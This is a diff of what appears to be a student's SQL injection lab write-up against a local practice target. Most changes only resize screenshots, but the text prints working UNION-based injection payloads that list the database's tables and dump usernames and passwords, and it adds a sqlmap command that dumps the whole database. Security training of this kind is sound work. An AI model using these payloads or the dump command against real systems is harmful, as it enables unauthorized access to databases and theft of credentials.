@@ -67,7 +67,7 @@ Reload privileges: Y
 **127.0.0.1:8090/Less-1?id=-1' union select 1,2,3,4--+**
 
 
-<img width="1197" height="370" alt="image" src="https://github.com/user-attachments/assets/7a3de22b-5754-4037-86b7-b209afcff33c" />
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/7a3de22b-5754-4037-86b7-b209afcff33c" />
 
 
 3.  A Union select that displays your own value for login name and password
@@ -76,7 +76,7 @@ Reload privileges: Y
 **127.0.0.1:8090/Less-1?id=-1' union select 1,"john","doe"--+**
 
 
-<img width="861" height="447" alt="image" src="https://github.com/user-attachments/assets/9873fc41-c5d3-4d68-8b7b-17c4bdea56ce" />
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/9873fc41-c5d3-4d68-8b7b-17c4bdea56ce" />
 
 
 4.  Another union that displays the mysql user and database
@@ -85,7 +85,7 @@ Reload privileges: Y
 **127.0.0.1:8090/Less-1?id=-1' union all select 1, user(), database()--+**
 
 
-<img width="736" height="502" alt="image" src="https://github.com/user-attachments/assets/163f6ae8-c6a9-4b04-b400-86b394be7c9c" />
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/163f6ae8-c6a9-4b04-b400-86b394be7c9c" />
 
 
 5.  A union that dumps all the tables in the current database
@@ -94,7 +94,7 @@ Reload privileges: Y
 **127.0.0.1:8090/Less-1?id=-1' union all select 1,'sec335',GROUP_CONCAT(Table_name SEPARATOR' ') FROM information_schema.tables--+**
 
 
-<img width="1132" height="680" alt="image" src="https://github.com/user-attachments/assets/d3450b1c-fa81-41be-9465-816f233b8116" />
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/d3450b1c-fa81-41be-9465-816f233b8116" />
 
 
 6.  A union that dumps all the usernames and passwords
@@ -102,5 +102,13 @@ Reload privileges: Y
 **127.0.0.1:8090/Less-1?id=-1' union all select 1, 'sec335', GROUP_CONCAT(username,' - ',password SEPARATOR':') FROM users--+**
 
 
-<img width="1025" height="553" alt="image" src="https://github.com/user-attachments/assets/2f47c83c-68b9-4ae3-bb3a-7ee2e19870a1" />
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/2f47c83c-68b9-4ae3-bb3a-7ee2e19870a1" />
 
+
+7. Run a SQLmap to dump the content of 127.0.0.1:8090
+
+
+sqlmap -u "http://127.0.0.1:8090/Less-1?id=1" -dump
+
+
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/d201f2bb-49ed-430e-8d15-e009f556a4ba" />
